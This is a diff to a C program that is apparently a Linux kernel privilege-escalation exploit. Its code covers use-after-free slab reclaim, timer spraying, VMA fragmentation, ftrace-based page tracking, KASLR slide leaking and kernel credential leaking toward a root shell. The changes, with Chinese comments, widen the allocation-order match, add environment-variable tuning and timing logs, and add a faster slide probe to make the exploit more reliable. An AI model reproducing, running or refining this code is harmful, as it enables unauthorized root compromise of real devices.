@@ -599,8 +599,18 @@ static int scan_page_free(const unsigned char *b, size_t n,
 {
     for (size_t i = 16; i + 12 <= n; i += 4)
     {
-        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
-            continue;
+        {
+            unsigned ord = u32(b, i + 8);
+
+            /*
+             * 页释放后可能与 buddy 合并成更高 order，再以合并块的头 pfn 被
+             * 分配。只要块起点仍是 victim 8 KiB slab 基址（bp == pfn），
+             * payload 的 8 KiB 就完整覆盖 victim slab，属有效命中。
+             * order==0 装不下 8 KiB payload，不算。
+             */
+            if (u64(b, i) != pfn || ord < 1 || ord > 10)
+                continue;
+        }
         if ((u32(b, i - 8) & 0xffff) == g_t_page_free)
             return 1;
     }
@@ -974,7 +984,19 @@ static void prefill_timers(int n)
 
 static int prepare_fragmented_range(void)
 {
-    size_t len = (size_t)VMA_COUNT * PAGE;
+    int vma = VMA_COUNT;
+    {
+        const char *e = getenv("VMA_COUNT");
+
+        if (e)
+        {
+            int v = atoi(e);
+
+            if (v >= 1000 && v <= 200000)
+                vma = v;
+        }
+    }
+    size_t len = (size_t)vma * PAGE;
     int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
     void *base;
     if (fd < 0 || ftruncate(fd, PAGE))
@@ -982,7 +1004,7 @@ static int prepare_fragmented_range(void)
     base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (base == MAP_FAILED)
         return -1;
-    for (unsigned long i = 0; i < VMA_COUNT; i++)
+    for (unsigned long i = 0; i < (unsigned long)vma; i++)
     {
         void *want = (char *)base + i * PAGE;
         if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
@@ -1671,6 +1693,19 @@ struct plant_res
 
 static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw);
+static void run_plant_impl(unsigned long long target, int tag, int mode,
+                           struct plant_res *res, unsigned char *raw);
+
+/* Measurement wrapper: record the whole native stage without changing its schedule. */
+static void run_plant(unsigned long long target, int tag, int mode,
+                      struct plant_res *res, unsigned char *raw)
+{
+    long t0 = now_ms();
+    run_plant_impl(target, tag, mode, res, raw);
+    logf("[timing] run_plant tag=%d mode=%d elapsed_s=%.3fs ok=%d retry=%d\n",
+         tag, mode, (now_ms() - t0) / 1000.0,
+         res ? res->ok : 0, res ? res->retry : 0);
+}
 
 static int stage_write(unsigned long long target, int mode,
                        const char *what, unsigned char *raw,
@@ -1783,8 +1818,18 @@ static int scan_page_alloc_ours(const unsigned char *b, size_t n,
     {
         int pid;
 
-        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
-            continue;
+        {
+            unsigned ord = u32(b, i + 8);
+
+            /*
+             * 页释放后可能与 buddy 合并成更高 order，再以合并块的头 pfn 被
+             * 分配。只要块起点仍是 victim 8 KiB slab 基址（bp == pfn），
+             * payload 的 8 KiB 就完整覆盖 victim slab，属有效命中。
+             * order==0 装不下 8 KiB payload，不算。
+             */
+            if (u64(b, i) != pfn || ord < 1 || ord > 10)
+                continue;
+        }
         if ((u32(b, i - 8) & 0xffff) != g_t_page_alloc)
             continue;
         pid = (int)u32(b, i - 4);
@@ -1805,8 +1850,18 @@ static int scan_page_alloc_any(const unsigned char *b, size_t n,
 {
     for (size_t i = 16; i + 12 <= n; i += 4)
     {
-        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
-            continue;
+        {
+            unsigned ord = u32(b, i + 8);
+
+            /*
+             * 页释放后可能与 buddy 合并成更高 order，再以合并块的头 pfn 被
+             * 分配。只要块起点仍是 victim 8 KiB slab 基址（bp == pfn），
+             * payload 的 8 KiB 就完整覆盖 victim slab，属有效命中。
+             * order==0 装不下 8 KiB payload，不算。
+             */
+            if (u64(b, i) != pfn || ord < 1 || ord > 10)
+                continue;
+        }
         if ((u32(b, i - 8) & 0xffff) != g_t_page_alloc)
             continue;
         *out_pid = (int)u32(b, i - 4);
@@ -1829,7 +1884,19 @@ static int scan_page_alloc_any(const unsigned char *b, size_t n,
 
 static void prime_order0_pcp(void)
 {
-    size_t len = (size_t)PCP_PRIME_PAGES * PAGE;
+    int pages = PCP_PRIME_PAGES;
+    {
+        const char *e = getenv("PCP_PRIME_PAGES");
+
+        if (e)
+        {
+            int v = atoi(e);
+
+            if (v >= 256 && v <= 65536)
+                pages = v;
+        }
+    }
+    size_t len = (size_t)pages * PAGE;
     unsigned char *m;
     long t0 = now_ms();
 
@@ -1846,8 +1913,8 @@ static void prime_order0_pcp(void)
     for (size_t o = 0; o < len; o += PAGE)
         m[o] = (unsigned char)(o >> 12);
     (void)munmap(m, len);
-    logf("[+] pcp primed %d pages in %ldms\n", PCP_PRIME_PAGES,
-         now_ms() - t0);
+    logf("[+] pcp primed %d pages in %.3fs\n", pages,
+         (now_ms() - t0) / 1000.0);
 }
 
 static void *spray_thread(void *x)
@@ -1886,8 +1953,8 @@ static void *spray_thread(void *x)
     return NULL;
 }
 
-static void run_plant(unsigned long long target, int tag, int mode,
-                      struct plant_res *res, unsigned char *raw)
+static void run_plant_impl(unsigned long long target, int tag, int mode,
+                           struct plant_res *res, unsigned char *raw)
 {
     unsigned long long ptrs[NTIMERS];
     unsigned long long pfn = 0, slab_pfn = 0;
@@ -2340,8 +2407,17 @@ static void run_plant(unsigned long long target, int tag, int mode,
      */
     long t1 = now_ms();
     int hit = 0, stolen = 0;
+    int wait_ms = 3000;
+    {
+        const char *w = getenv("BURST_WAIT_MS");
 
-    while (!hit && now_ms() - t1 < 3000)
+        if (w)
+            wait_ms = atoi(w);
+        if (wait_ms < 200)
+            wait_ms = 200;
+    }
+
+    while (!hit && now_ms() - t1 < wait_ms)
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
         {
@@ -2384,8 +2460,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
         if (m > 0 && !stolen)
             (void)scan_page_alloc_any(raw, (size_t)m, slab_pfn, &stolen);
     }
-    logf("[+] plant%d free_seen=%d burst hit=%d stolen_by=%d after %ldms\n",
-         tag, free_seen, hit, stolen, now_ms() - t1);
+    logf("[+] plant%d free_seen=%d burst hit=%d stolen_by=%d after %.3fs\n",
+         tag, free_seen, hit, stolen, (now_ms() - t1) / 1000.0);
     if (!hit)
     {
         logf("[-] plant%d burst missed (%s); holding zombie, retry\n", tag,
@@ -2429,8 +2505,12 @@ static unsigned long long leak_cred(unsigned char *raw,
                                     int shell_mode,
                                     unsigned long long *task_out)
 {
+    long total_t0 = now_ms();
     for (int attempt = 0; attempt < 4; attempt++)
     {
+        long attempt_t0 = now_ms();
+        long scan_elapsed = 0;
+        long child_ready_elapsed = 0;
         int go[2], st[2];
         pid_t p;
         long n;
@@ -2497,6 +2577,7 @@ static unsigned long long leak_cred(unsigned char *raw,
          * land several hundred ms later, and the run then fails with R=0.
          * Read the pipe repeatedly instead and stop at the first record.
          */
+        long scan_t0 = now_ms();
         for (int w = 0; w < 25 && !R; w++)
         {
             usleep(20000);
@@ -2511,15 +2592,27 @@ static unsigned long long leak_cred(unsigned char *raw,
             }
             tc = scan_task_allocs(raw, (size_t)n, getpid(), &task);
         }
+        scan_elapsed = now_ms() - scan_t0;
         trace_stop();
         if (R && (!g_fake_stage || task))
         {
             struct pollfd pf = {.fd = st[0], .events = POLLIN};
+            long child_ready_t0 = now_ms();
+            int wait_result = poll(&pf, 1, 2000);
+            int read_result = wait_result > 0
+                    ? (int)read(st[0], &hello, sizeof(hello)) : -1;
+            child_ready_elapsed = now_ms() - child_ready_t0;
 
-            if (poll(&pf, 1, 2000) > 0 &&
-                read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
+            if (wait_result > 0 &&
+                read_result == (int)sizeof(hello) &&
                 hello == CHILD_HELLO)
             {
+                logf("[timing] leak_cred attempt=%d scan_s=%.3fs child_ready_s=%.3fs "
+                     "total_s=%.3fs result=hit\n", attempt,
+                     scan_elapsed / 1000.0, child_ready_elapsed / 1000.0,
+                     (now_ms() - attempt_t0) / 1000.0);
+                logf("[timing] leak_cred total_s=%.3fs result=hit\n",
+                     (now_ms() - total_t0) / 1000.0);
                 logf("[cred] attempt=%d child=%d R=%#llx site_low=%#llx "
                      "recs=%d loose=%d task=%#llx task_recs=%d\n",
                      attempt, p, R, site & 0x1fffff, c, loose, task, tc);
@@ -2553,7 +2646,13 @@ static unsigned long long leak_cred(unsigned char *raw,
                 waitpid(p, NULL, 0);
             }
         }
+        logf("[timing] leak_cred attempt=%d scan_s=%.3fs child_ready_s=%.3fs "
+             "total_s=%.3fs result=miss\n", attempt,
+             scan_elapsed / 1000.0, child_ready_elapsed / 1000.0,
+             (now_ms() - attempt_t0) / 1000.0);
     }
+    logf("[timing] leak_cred total_s=%.3fs result=miss\n",
+         (now_ms() - total_t0) / 1000.0);
     return 0;
 }
 
@@ -3136,6 +3235,84 @@ static void bump_trace_buffer(void)
     logf("[+] buffer_size_kb=%d\n", cur);
 }
 
+/*
+ * 轻探针：只取 do_timer_create 里 kmem_cache_alloc 的返回地址 site0 来算
+ * KASLR slide。不需要 UAF / 50000 VMA / exec 竞态 / spray —— 那些是
+ * run_plant 为了拿任意写才付的代价。旧实现让探针走完整 run_plant(mode=3)，
+ * 实测 5.244 s，其中 3.001 s 在等一个和 slide 完全无关的页回收。
+ *
+ * 前置：conf 里必须有 timer_site（本机日志的 slide 正是这条路来的）。
+ * 返回：0 = 命中且 2 MB 对齐；-2 = 算出了但未对齐；-1 = 失败（调用方回退完整 plant）。
+ */
+static int probe_slide(unsigned char *raw, unsigned long long *out_slide)
+{
+    int go_p[2];
+    pid_t c;
+    unsigned long long site = 0;
+    unsigned long long ptrs[8];
+    long t0 = now_ms();
+    long m;
+
+    if (!g_cfg.timer_site)
+        return -1;
+    if (pipe(go_p))
+        return -1;
+    c = fork();
+    if (c < 0)
+    {
+        close(go_p[0]);
+        close(go_p[1]);
+        return -1;
+    }
+    if (c == 0)
+    {
+        char b;
+        timer_t t;
+        struct sigevent ev;
+
+        close(go_p[1]);
+        pin(g_cpu);
+        memset(&ev, 0, sizeof(ev));
+        ev.sigev_notify = SIGEV_NONE;
+        if (read(go_p[0], &b, 1) != 1)  /* 等父进程先 tracing_on */
+            _exit(1);
+        for (int i = 0; i < 8; i++)
+            if (timer_create(CLOCK_THREAD_CPUTIME_ID, &ev, &t))
+                break;
+        _exit(0);
+    }
+    close(go_p[0]);
+    trace_start();                     /* 先开 trace，再放子进程，记录才不会漏 */
+    if (write(go_p[1], "g", 1) != 1)
+        logf("[!] slide probe go failed\n");
+    close(go_p[1]);
+    /*
+     * 最多试 3 轮、逐 CPU 找：pin 理论上保证记录落在 g_cpu，但系统忙时
+     * 子进程可能被调度到别处；探针 miss 会回退完整 plant（多 5 s），
+     * 所以这里多花几毫秒换确定性。
+     */
+    for (int tries = 0; tries < 3 && !site; tries++)
+    {
+        usleep(3000);
+        for (int cpu = 0; cpu < 8 && !site; cpu++)
+        {
+            m = read_cpu(cpu, raw, 4u << 20);
+            if (m > 0)
+                (void)scan_timer_allocs(raw, (size_t)m, (int)c, ptrs, 8,
+                                        &site);
+        }
+    }
+    kill(c, SIGKILL);
+    waitpid(c, NULL, 0);
+    trace_stop();
+    logf("[timing] slide_probe elapsed_s=%.3fs site=%s\n",
+         (now_ms() - t0) / 1000.0, site ? "hit" : "miss");
+    if (!site)
+        return -1;
+    *out_slide = site - g_cfg.timer_site;
+    return (*out_slide & 0x1fffffULL) ? -2 : 0;
+}
+
 int main(int argc, char **argv)
 {
     unsigned char *raw;
@@ -3278,6 +3455,19 @@ int main(int argc, char **argv)
         write_ksu_script();
     ensure_pool();
     ensure_raw();
+    /*
+     * 常驻 raw fd 从打开到第一次 burst 之间没有任何消费者读过，首轮 plant
+     * 一开始就落后于 per-cpu ring；扫描期间新记录覆盖旧记录，页回收记录就
+     * 可能被冲掉（对应日志里首轮 3.001 s 未命中、后续 plant 25–67 ms 命中）。
+     * 先把积压抽干，让首轮从实时位置开始。
+     */
+    {
+        unsigned char tmp[65536];
+
+        for (int c = 0; c < 8; c++)
+            while (read(g_rawfd[c], tmp, sizeof(tmp)) > 0)
+                ;
+    }
 
     if (!g_fake_stage)
     {
@@ -3345,13 +3535,21 @@ int main(int argc, char **argv)
          */
         if (!g_slide)
         {
-            struct plant_res pr;
-            int a;
+            int rc = probe_slide(raw, &g_slide);
 
-            memset(&pr, 0, sizeof(pr));
-            for (a = 0; a < 3 && !g_slide; a++)
-                run_plant(0, a + 1, 3, &pr, raw);
-            logf("[+] slide=%#llx (probe)\n", g_slide);
+            if (rc == 0)
+                logf("[+] slide=%#llx (probe)\n", g_slide);
+            else
+            {
+                struct plant_res pr;
+                int a;
+
+                g_slide = 0;   /* -2 会留下未对齐值，回退重算 */
+                memset(&pr, 0, sizeof(pr));
+                for (a = 0; a < 3 && !g_slide; a++)
+                    run_plant(0, a + 1, 3, &pr, raw);
+                logf("[+] slide=%#llx (probe fallback)\n", g_slide);
+            }
         }
         if (!g_slide)
             park_forever("no KASLR slide");
@@ -3620,7 +3818,7 @@ int main(int argc, char **argv)
             snprintf(p2, sizeof(p2), "/proc/%d/stat", C);
             if (stat(p2, &stt) != 0)
             {
-                logf("[survive] child GONE (reaped) after %d ms\n", k * 50);
+                logf("[survive] child GONE (reaped) after %.2fs\n", k * 0.05);
                 break;
             }
             /*
@@ -3644,19 +3842,19 @@ int main(int argc, char **argv)
 
                         if (st == 'Z')
                         {
-                            logf("[survive] child became ZOMBIE at %d ms (already dead)\n",
-                                 k * 50);
+                            logf("[survive] child became ZOMBIE at %.2fs (already dead)\n",
+                                 k * 0.05);
                             break;
                         }
                         if (k == 0 || k % 20 == 0)
-                            logf("[survive] t=%dms state=%c\n", k * 50, st);
+                            logf("[survive] t=%.2fs state=%c\n", k * 0.05, st);
                     }
                 }
             }
             usleep(50000);
         }
         if (k == 120)
-            logf("[survive] child still alive after 6000 ms\n");
+            logf("[survive] child still alive after 6.00s\n");
     }
 
     {
